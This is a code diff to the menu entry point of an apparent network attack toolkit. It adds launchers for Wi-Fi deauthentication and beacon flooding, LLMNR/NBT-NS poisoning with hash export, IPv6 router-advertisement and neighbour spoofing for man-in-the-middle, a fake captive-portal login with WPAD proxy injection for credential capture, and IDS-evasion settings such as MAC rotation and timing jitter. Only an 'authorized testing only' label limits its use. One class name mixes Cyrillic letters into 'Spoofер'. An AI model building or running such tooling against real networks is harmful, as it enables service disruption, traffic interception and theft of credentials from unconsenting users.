@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-Spoof Toolkit v2.0 — Entry point.
+Spoof Toolkit v2.1 — Entry point.
 Animated banner, preflight check, interactive menu.
 Usage: sudo python3 spoof_toolkit.py [--preflight] [--prism] [--version]
 """
@@ -377,6 +377,325 @@ def _channel_hop(session: Session) -> None:
         pass
 
 
+# ── 802.11 Wireless Attacks Submenu ─────────────────────────────────────────
+
+def wireless_attacks_submenu(session: Session) -> None:
+    """802.11 Deauth + Beacon Flood + AP Scanner."""
+    menu = Menu("802.11 Wireless Attacks", breadcrumbs=["Main"])
+    menu.add("1", "Deauth          — kick client(s) off an AP",           lambda: _run_deauth(session))
+    menu.add("2", "Beacon Flood    — flood airwaves with fake SSIDs",      lambda: _run_beacon_flood(session))
+    menu.add("3", "AP Scanner      — passive beacon scan for APs",         lambda: _run_ap_scan(session))
+    menu.add("4", "Client Scanner  — find clients on a specific AP",       lambda: _run_client_scan(session))
+    menu.add("─", "", lambda: None)
+    menu.add("0", "Back to main menu", menu.stop)
+    menu.run()
+
+
+def _run_deauth(session: Session) -> None:
+    """Configure and launch 802.11 deauth attack."""
+    from attacks.deauth import Deauth80211, BROADCAST_MAC
+    d = Deauth80211(session)
+
+    iface = PromptHelper.iface("Monitor interface", session.monitor_iface or session.iface)
+    session.monitor_iface = iface
+    session.iface = iface
+
+    d.bssid = PromptHelper.text("Target AP BSSID (e.g. aa:bb:cc:dd:ee:ff)", "")
+    if not d.bssid:
+        console.print("  [red]BSSID is required[/red]")
+        return
+
+    d.channel = PromptHelper.integer("AP Channel", 6)
+    target = PromptHelper.text("Target client MAC (blank=broadcast all)", "")
+    d.target_mac = target.strip() or BROADCAST_MAC
+    d.count = PromptHelper.integer("Number of bursts (0=∞)", 0)
+    d.interval = float(PromptHelper.text("Interval between bursts (sec)", "0.1"))
+
+    try:
+        asyncio.run(d.start())
+    except KeyboardInterrupt:
+        pass
+
+
+def _run_beacon_flood(session: Session) -> None:
+    """Configure and launch beacon flood."""
+    from attacks.beacon_flood import BeaconFlood
+    bf = BeaconFlood(session)
+
+    iface = PromptHelper.iface("Monitor interface", session.monitor_iface or session.iface)
+    session.monitor_iface = iface
+    session.iface = iface
+
+    mode = PromptHelper.choice("SSID mode", ["random", "funny", "sequential", "wordlist", "list"])
+    bf.ssid_mode = mode
+    bf.channel = PromptHelper.integer("Channel to flood", 6)
+    bf.randomize_bssid = PromptHelper.confirm("Randomize BSSID per frame?")
+
+    if mode == "wordlist":
+        bf.wordlist_path = PromptHelper.text("Wordlist file path", "wordlists/domains.txt")
+    elif mode == "list":
+        raw = PromptHelper.text("SSIDs (comma-separated)", "FreeWifi,OpenAP,Hotspot")
+        bf.ssid_list = [s.strip() for s in raw.split(",") if s.strip()]
+
+    rate_str = PromptHelper.text("Beacons per second (~100 default)", "100")
+    try:
+        bf.interval = 1.0 / max(1, int(rate_str))
+    except ValueError:
+        bf.interval = 0.01
+
+    try:
+        asyncio.run(bf.start())
+    except KeyboardInterrupt:
+        pass
+
+
+def _run_ap_scan(session: Session) -> None:
+    """Passive AP beacon scan."""
+    from attacks.deauth import APScanner
+    iface = PromptHelper.iface("Monitor interface", session.monitor_iface or session.iface)
+    duration = float(PromptHelper.text("Scan duration (seconds)", "15"))
+    scanner = APScanner(iface, duration)
+    try:
+        asyncio.run(scanner.scan())
+        scanner.print_results()
+    except KeyboardInterrupt:
+        scanner.print_results()
+    input("\n  Press Enter to continue...")
+
+
+def _run_client_scan(session: Session) -> None:
+    """Scan for clients on a specific BSSID."""
+    from attacks.deauth import scan_clients
+    iface = PromptHelper.iface("Monitor interface", session.monitor_iface or session.iface)
+    bssid = PromptHelper.text("AP BSSID", "")
+    if not bssid:
+        console.print("  [red]BSSID required[/red]")
+        return
+    duration = float(PromptHelper.text("Scan duration (seconds)", "10"))
+    console.print(f"  [*] Scanning for clients on {bssid}...")
+    clients = scan_clients(iface, bssid, duration)
+    if clients:
+        console.print(f"  [green]Found {len(clients)} client(s):[/green]")
+        for c in clients:
+            console.print(f"    {c}")
+    else:
+        console.print("  [yellow]No clients detected.[/yellow]")
+    input("\n  Press Enter to continue...")
+
+
+# ── LLMNR / NBT-NS Submenu ───────────────────────────────────────────────────
+
+def llmnr_submenu(session: Session) -> None:
+    """LLMNR / NBT-NS / mDNS poisoning submenu."""
+    menu = Menu("LLMNR / NBT-NS Poisoner", breadcrumbs=["Main"])
+    menu.add("1", "Start poisoner  — LLMNR + NBT-NS + mDNS", lambda: _run_llmnr(session))
+    menu.add("─", "", lambda: None)
+    menu.add("0", "Back to main menu", menu.stop)
+    menu.run()
+
+
+def _run_llmnr(session: Session) -> None:
+    from attacks.llmnr_nbt import LLMNRPoisoner
+
+    iface = PromptHelper.iface("Interface", session.iface or "eth0")
+    session.iface = iface
+
+    if not session.attacker_ip:
+        from attacks.arp_spoof import get_attacker_ip, get_attacker_mac
+        session.attacker_ip  = get_attacker_ip(iface)
+        session.attacker_mac = get_attacker_mac(iface)
+
+    p = LLMNRPoisoner(session)
+    poison_all = PromptHelper.confirm("Poison ALL hostname queries?")
+    p._poison_all = poison_all
+    if not poison_all:
+        raw = PromptHelper.text("Target hostnames (comma-separated)", "fileserver,nas,share")
+        p._targets = [h.strip() for h in raw.split(",") if h.strip()]
+
+    try:
+        asyncio.run(p.start())
+    except KeyboardInterrupt:
+        pass
+
+    # Offer to export captured hashes
+    if p.captured_hashes and PromptHelper.confirm("Export captured hashes to file?"):
+        path = PromptHelper.text("Output path", "output/hashes.txt")
+        p.export_hashes(path)
+
+
+# ── IPv6 Attacks Submenu ─────────────────────────────────────────────────────
+
+def ipv6_submenu(session: Session) -> None:
+    """IPv6 attack submenu (RA + NDP spoofing)."""
+    menu = Menu("IPv6 Attacks", breadcrumbs=["Main"])
+    menu.add("1", "RA Spoof  — ICMPv6 Router Advertisement (gateway hijack)", lambda: _run_ra_spoof(session))
+    menu.add("2", "NDP Spoof — Neighbor Advertisement poison (IPv6 ARP)",      lambda: _run_ndp_spoof(session))
+    menu.add("3", "Full IPv6 MitM — RA + NDP + forwarding",                    lambda: _run_ipv6_mitm(session))
+    menu.add("─", "", lambda: None)
+    menu.add("0", "Back to main menu", menu.stop)
+    menu.run()
+
+
+def _run_ra_spoof(session: Session) -> None:
+    from attacks.icmpv6_ra import ICMPv6RASpoofер
+
+    ra = ICMPv6RASpoofер(session)
+    ra.attacker_ipv6 = PromptHelper.text("Attacker IPv6 (link-local)", "fe80::1")
+    ra.prefix = PromptHelper.text("Prefix to advertise", "fd00::/64")
+    ra.dns_ipv6 = PromptHelper.text("Rogue DNS IPv6 (blank=attacker)", "")
+    ra.mode = PromptHelper.choice("Mode", ["periodic", "responsive", "flood"])
+    if ra.mode == "periodic":
+        ra.interval = float(PromptHelper.text("RA interval (seconds)", "30"))
+
+    try:
+        asyncio.run(ra.start())
+    except KeyboardInterrupt:
+        pass
+
+
+def _run_ndp_spoof(session: Session) -> None:
+    from attacks.ndp_spoof import NDPSpoofer
+
+    n = NDPSpoofer(session)
+    n.target_ipv6  = PromptHelper.text("Target IPv6 address", "")
+    n.gateway_ipv6 = PromptHelper.text("Gateway IPv6 address", "fe80::1")
+    n.mode = PromptHelper.choice("Mode", ["mitm", "dos", "oneway", "responsive"])
+
+    try:
+        asyncio.run(n.start())
+    except KeyboardInterrupt:
+        pass
+
+
+def _run_ipv6_mitm(session: Session) -> None:
+    """Launch RA + NDP concurrently for full IPv6 MitM."""
+    from attacks.icmpv6_ra import ICMPv6RASpoofер
+    from attacks.ndp_spoof import NDPSpoofer
+
+    iface = PromptHelper.iface("Interface", session.iface or "eth0")
+    session.iface = iface
+
+    ra = ICMPv6RASpoofер(session)
+    ra.attacker_ipv6 = PromptHelper.text("Attacker link-local IPv6", "fe80::1")
+    ra.prefix = PromptHelper.text("Prefix to advertise", "fd00::/64")
+    ra.mode = "responsive"
+
+    ndp = NDPSpoofer(session)
+    ndp.target_ipv6  = PromptHelper.text("Target IPv6", "")
+    ndp.gateway_ipv6 = PromptHelper.text("Gateway IPv6", "fe80::1")
+    ndp.attacker_ipv6 = ra.attacker_ipv6
+    ndp.mode = "mitm"
+
+    async def _ipv6_mitm_runner():
+        await asyncio.gather(ra.start(), ndp.start())
+
+    try:
+        asyncio.run(_ipv6_mitm_runner())
+    except KeyboardInterrupt:
+        pass
+
+
+# ── Captive Portal Submenu ───────────────────────────────────────────────────
+
+def portal_submenu(session: Session) -> None:
+    """Captive portal submenu."""
+    menu = Menu("Captive Portal", breadcrumbs=["Main"])
+    menu.add("1", "Start portal     — serve fake login page",           lambda: _run_portal(session))
+    menu.add("2", "WPAD injection   — browser proxy auto-config",       lambda: _run_wpad(session))
+    menu.add("3", "Portal + WPAD    — combined credential capture",     lambda: _run_portal_wpad(session))
+    menu.add("─", "", lambda: None)
+    menu.add("0", "Back to main menu", menu.stop)
+    menu.run()
+
+
+def _run_portal(session: Session) -> None:
+    from attacks.captive_portal import CaptivePortal
+    cp = CaptivePortal(session)
+    cp.template = PromptHelper.choice("Portal template", ["hotel", "corporate", "cafe", "isp"])
+    cp.port = PromptHelper.integer("Listen port", 8080)
+    try:
+        asyncio.run(cp.start())
+    except KeyboardInterrupt:
+        cp.print_captures()
+
+
+def _run_wpad(session: Session) -> None:
+    from attacks.wpad import WPADServer
+    w = WPADServer(session)
+
+    if not session.attacker_ip:
+        from attacks.arp_spoof import get_attacker_ip
+        session.attacker_ip = get_attacker_ip(session.iface or "eth0")
+
+    w.proxy_host = session.attacker_ip
+    w.proxy_port = PromptHelper.integer("Proxy port (traffic interceptor)", 8080)
+    w.port = PromptHelper.integer("WPAD HTTP listen port", 80)
+    inject = PromptHelper.confirm("Inject WPAD DNS rules into session?")
+    if inject:
+        w.inject_dns_rules()
+
+    try:
+        asyncio.run(w.start())
+    except KeyboardInterrupt:
+        pass
+
+
+def _run_portal_wpad(session: Session) -> None:
+    """Run captive portal + WPAD server together."""
+    from attacks.captive_portal import CaptivePortal
+    from attacks.wpad import WPADServer
+
+    iface = PromptHelper.iface("Interface", session.iface or "eth0")
+    session.iface = iface
+    if not session.attacker_ip:
+        from attacks.arp_spoof import get_attacker_ip, get_attacker_mac
+        session.attacker_ip  = get_attacker_ip(iface)
+        session.attacker_mac = get_attacker_mac(iface)
+
+    cp = CaptivePortal(session)
+    cp.template = PromptHelper.choice("Portal template", ["hotel", "corporate", "cafe", "isp"])
+    cp.port = 8080
+
+    w = WPADServer(session)
+    w.proxy_host = session.attacker_ip
+    w.proxy_port = 8080
+    w.port = 80
+    w.inject_dns_rules()
+
+    async def _combined():
+        await asyncio.gather(cp.start(), w.start())
+
+    try:
+        asyncio.run(_combined())
+    except KeyboardInterrupt:
+        cp.print_captures()
+
+
+# ── Evasion / Jitter Config ──────────────────────────────────────────────────
+
+def evasion_submenu(session: Session) -> None:
+    """Evasion and timing configuration."""
+    menu = Menu("Evasion Settings", breadcrumbs=["Main"])
+    menu.add("1", f"Timing jitter   — current: ±{session.timing_jitter:.2f}s",
+             lambda: _set_jitter(session))
+    menu.add("2", f"MAC randomize   — current: {session.mac_randomize}",
+             lambda: _toggle_mac_rand(session))
+    menu.add("─", "", lambda: None)
+    menu.add("0", "Back to main menu", menu.stop)
+    menu.run()
+
+
+def _set_jitter(session: Session) -> None:
+    jitter = float(PromptHelper.text("Timing jitter in seconds (0=off, 0.5=±0.5s)", "0.0"))
+    session.timing_jitter = max(0.0, jitter)
+    console.print(f"  [green]✓ Timing jitter set to ±{session.timing_jitter:.2f}s[/green]")
+
+
+def _toggle_mac_rand(session: Session) -> None:
+    session.mac_randomize = not session.mac_randomize
+    console.print(f"  [green]✓ MAC randomization: {session.mac_randomize}[/green]")
+
+
 # ── PRISM Dashboard ──────────────────────────────────────────────────────────
 
 def launch_prism(session: Session) -> None:
@@ -439,20 +758,29 @@ def main_menu(session: Session) -> None:
     show_banner(session)
 
     menu = Menu(
-        t("menu_title", "SPOOF TOOLKIT — INTERACTIVE MENU"),
+        t("menu_title", "SPOOF TOOLKIT v2.1 — INTERACTIVE MENU"),
         subtitle="Authorized security testing only",
     )
-    menu.add("1", t("menu_arp",      "ARP Spoofing       — cache poison, MitM, DoS, one-way"),    lambda: arp_submenu(session))
-    menu.add("2", t("menu_dns",      "DNS Spoofing       — domain hijack, spoof-all, rules file"), lambda: dns_submenu(session))
-    menu.add("3", t("menu_mitm",     "Combined MitM      — full ARP + DNS + credential chain"),    lambda: mitm_submenu(session))
-    menu.add("4", t("menu_ssl",      "SSL Strip          — HTTPS downgrade interception"),          lambda: ssl_submenu(session))
-    menu.add("5", t("menu_dhcp",     "Rogue DHCP         — gateway hijack via fake DHCP server"),  lambda: dhcp_submenu(session))
+    # ── Layer 2 / 3 (Ethernet + IP) ──────────────────────────────────────
+    menu.add("1", t("menu_arp",    "ARP Spoofing       — cache poison, MitM, DoS, one-way"),    lambda: arp_submenu(session))
+    menu.add("2", t("menu_dns",    "DNS Spoofing       — domain hijack, spoof-all, NXDOMAIN"),   lambda: dns_submenu(session))
+    menu.add("3", t("menu_mitm",   "Combined MitM      — ARP + DNS + credential capture chain"), lambda: mitm_submenu(session))
+    menu.add("4", t("menu_ssl",    "SSL Strip          — HTTPS downgrade interception"),          lambda: ssl_submenu(session))
+    menu.add("5", t("menu_dhcp",   "Rogue DHCP         — gateway hijack via fake DHCP server"),  lambda: dhcp_submenu(session))
+    # ── 802.11 Wireless ───────────────────────────────────────────────────
     menu.add("─", "", lambda: None)
-    menu.add("6", t("menu_wireless", "Wireless Adapter   — detect, monitor mode, channel hop"),    lambda: wireless_submenu(session))
-    menu.add("7", t("menu_prism",    "PRISM Dashboard    — live 3-panel TUI attack monitor"),       lambda: launch_prism(session))
-    menu.add("8", t("menu_report",   "Session Report     — generate JSON / Markdown / HTML"),       lambda: generate_report(session))
-    menu.add("9", t("menu_preflight","Preflight Check    — verify all dependencies and privileges"),lambda: run_preflight())
-    menu.add("L", t("menu_language", "Language           — switch UI language"),                    lambda: language_submenu(session))
+    menu.add("6", "802.11 Wireless  — deauth, beacon flood, AP/client scan",  lambda: wireless_attacks_submenu(session))
+    menu.add("7", "LLMNR / NBT-NS   — Responder-style hash capture",          lambda: llmnr_submenu(session))
+    menu.add("8", "IPv6 Attacks     — RA spoof + NDP poison (IPv6 MitM)",     lambda: ipv6_submenu(session))
+    menu.add("9", "Captive Portal   — fake login page + WPAD proxy inject",   lambda: portal_submenu(session))
+    # ── Infrastructure ────────────────────────────────────────────────────
+    menu.add("─", "", lambda: None)
+    menu.add("A", t("menu_wireless", "Wireless Adapter   — detect, monitor mode, channel hop"),   lambda: wireless_submenu(session))
+    menu.add("E", "Evasion          — timing jitter, MAC rotate, IDS evasion",lambda: evasion_submenu(session))
+    menu.add("P", t("menu_prism",    "PRISM Dashboard    — live 3-panel TUI attack monitor"),      lambda: launch_prism(session))
+    menu.add("R", t("menu_report",   "Session Report     — generate JSON / Markdown / HTML"),      lambda: generate_report(session))
+    menu.add("F", t("menu_preflight","Preflight Check    — verify all dependencies and privileges"),lambda: run_preflight())
+    menu.add("L", t("menu_language", "Language           — switch UI language"),                   lambda: language_submenu(session))
     menu.add("─", "", lambda: None)
     menu.add("0", t("menu_exit",     "Exit"), lambda: _exit(session))
     menu.run()
@@ -498,7 +826,7 @@ def main() -> None:
     args = parse_args()
 
     if args.version:
-        print("Spoof Toolkit v2.0 — by amibhai | authorized testing only")
+        print("Spoof Toolkit v2.1 — by amibhai | authorized testing only")
         sys.exit(0)
 
     # Bootstrap session
